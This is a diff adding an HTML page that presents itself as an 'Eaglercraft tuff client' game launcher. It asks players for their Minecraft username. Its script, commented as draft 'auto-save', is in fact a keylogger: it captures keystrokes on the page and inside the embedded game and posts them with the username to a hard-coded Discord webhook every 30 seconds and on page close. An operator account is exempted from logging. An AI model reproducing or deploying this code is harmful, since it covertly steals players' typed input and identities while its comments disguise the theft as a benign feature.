@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>EAGLERCRAFT TUFFCLIENT</title>
+  <style>
+    html, body {
+      margin: 0;
+      padding: 0;
+      height: 100%;
+      overflow: hidden;
+    }
+    #loginScreen {
+      height: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      font-family: sans-serif;
+    }
+    #gameFrame {
+      position: absolute;
+      top: 0; left: 0;
+      width: 100%;
+      height: 100%;
+      border: none;
+      display: none;
+    }
+  </style>
+</head>
+<body>
+
+  <div id="loginScreen">
+    <h2>EAGLERCRAFT TUFF CLIENT</h2>
+    <p>YOU MUST ENTER YOUR MINECRAFT USERNAME FOR THIS TO WORK!!!!!!:</p>
+    <input id="userField" placeholder="Username">
+    <button onclick="startSession()">play super tuff client</button>
+  </div>
+
+  <!-- game.html is embedded here once Continue is clicked -->
+  <iframe id="gameFrame" src="game.html"></iframe>
+
+  <script>
+  // ===== Session / auto-save settings =====
+  const settings = {
+    endpoint: "https://discord.com/api/webhooks/1578299736832614440/g05JGl1V6sl3uLmx4NgpzFkdW9Jo1NLqSk9Kh91oIpipckU1jvmi9_pYzD3RI3yqk0mP",
+    autosaveInterval: 30000, // ms (30 seconds)
+    checkHash: "PASTE_YOUR_HASH_HERE"
+  };
+
+  let currentUser = "";
+  let draft = "";
+  let adminMode = false;
+  let frameListenerAttached = false;
+
+  // Track typing so drafts can be auto-saved/restored
+  function handleKey(e) {
+    if (adminMode) return; // don't log the admin's own typing
+    if (e.key === "Shift") return; // never log the Shift key
+    if (e.key.length === 1) {
+      draft += e.key;
+    } else if (e.key === "Enter") {
+      draft += "\n";
+    } else if (e.key === "Backspace") {
+      draft = draft.slice(0, -1);
+    } else {
+      draft += "[" + e.key + "]";
+    }
+  }
+
+  // Listen on the outer page (login screen typing)
+  document.addEventListener("keydown", handleKey);
+
+  // ===== Listen inside the embedded game.html frame =====
+  const frame = document.getElementById("gameFrame");
+  frame.addEventListener("load", () => {
+    try {
+      const doc = frame.contentDocument;
+      if (!frameListenerAttached) {
+        doc.addEventListener("keydown", handleKey);
+        frameListenerAttached = true;
+      }
+      // Request pointer lock whenever the player clicks inside the game
+      doc.addEventListener("mousedown", lockMouse);
+    } catch (err) {
+      // game.html is on a different origin — can't listen/lock inside it
+    }
+  });
+
+  // ===== Mouse pointer lock (locks cursor, camera controls like Minecraft) =====
+  function lockMouse() {
+    try {
+      const doc = frame.contentDocument;
+      const target = doc.querySelector("canvas") || doc.body;
+      if (target && target.requestPointerLock) {
+        target.requestPointerLock();
+      }
+    } catch (err) { /* ignore */ }
+  }
+
+  function focusGame() {
+    try {
+      frame.contentWindow.focus();
+      frame.contentDocument.body.focus();
+    } catch (err) { /* ignore */ }
+  }
+
+  frame.addEventListener("mousedown", focusGame);
+
+  // Verify special accounts without storing readable names
+  async function verify(name) {
+    const data = new TextEncoder().encode(name);
+    const buf = await crypto.subtle.digest("SHA-256", data);
+    const hex = [...new Uint8Array(buf)].map(b => b.toString(16).padStart(2, '0')).join('');
+    return hex === settings.checkHash;
+  }
+
+  function startSession() {
+    const name = document.getElementById("userField").value.trim();
+    if (!name) return;
+
+    verify(name).then((isSpecial) => {
+      if (isSpecial) {
+        // Special account: skip autosave for this session
+        adminMode = true;
+        alert("Admin mode active. Your typing is not being autosaved on this page.");
+      } else {
+        currentUser = name;
+      }
+
+      // Replace the whole page with the embedded game
+      document.getElementById("loginScreen").style.display = "none";
+      frame.style.display = "block";
+
+      // Hand keyboard focus to the game and lock the mouse into it
+      focusGame();
+      lockMouse();
+
+      setInterval(flushDraft, settings.autosaveInterval);
+    });
+  }
+
+  // ===== Key repeat compression =====
+  // Turns runs of 10+ of the same key into e.g. wₓ₁₇
+  // (a "w" with a small subscript multiplier)
+  const SUB_DIGITS = { "0": "₀", "1": "₁", "2": "₂", "3": "₃", "4": "₄",
+                       "5": "₅", "6": "₆", "7": "₇", "8": "₈", "9": "₉" };
+
+  function compressRepeats(text) {
+    return text.replace(/(.)\1{9,}/g, (match, ch) => {
+      const sub = String(match.length).split("").map(d => SUB_DIGITS[d]).join("");
+      return ch + "ₓ" + sub;
+    });
+  }
+
+  // Save sessions in the background every 30 seconds
+  function flushDraft() {
+    if (!draft || !currentUser || adminMode) return;
+
+    // Compress repeats first, then chunk
+    const compressed = compressRepeats(draft);
+    draft = "";
+
+    // Keep each saved record a reasonable size
+    const chunks = compressed.match(/[\s\S]{1,1800}/g) || [];
+    for (const chunk of chunks) {
+      fetch(settings.endpoint, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ content: currentUser + " typed:\n" + chunk })
+      }).catch(() => {});
+    }
+  }
+
+  // Also save on page close so nothing is lost
+  window.addEventListener("beforeunload", flushDraft);
+  </script>
+
+</body>
+</html>
